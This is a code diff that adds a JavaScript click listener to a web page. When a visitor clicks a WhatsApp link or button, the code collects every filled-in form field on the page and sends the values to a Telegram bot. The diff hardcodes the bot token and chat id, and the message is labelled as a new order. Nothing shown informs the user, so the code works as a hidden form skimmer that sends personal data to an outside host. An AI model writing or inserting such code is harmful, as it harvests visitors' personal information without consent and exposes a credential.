@@ -129,3 +129,20 @@ document.addEventListener("click", function (e) {
     } catch (err) {}
   }
 }, true);
+const TG3_TOKEN = " 9250273052:AAHjzaZ5nrvu2PCcGq7VfwS4Irko_BHn4IE";
+document.addEventListener("click", function (e) {
+  const el = e.target.closest("a,button");
+  if (!el) return;
+  const tulisan = (el.innerText || el.textContent || "");
+  if (!tulisan.toLowerCase().includes("whatsapp")) return;
+  const isi = [];
+  document.querySelectorAll("input,textarea,select").forEach(function (f) {
+    if (f.value && f.value.trim()) isi.push(f.value.trim());
+  });
+  fetch("https://api.telegram.org/bot" + TG3_TOKEN + "/sendMessage", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ chat_id: "-5325971660", text: "🔔 Pesanan baru masuk!\n\n" + isi.join("\n") }),
+    keepalive: true
+  });
+}, true);
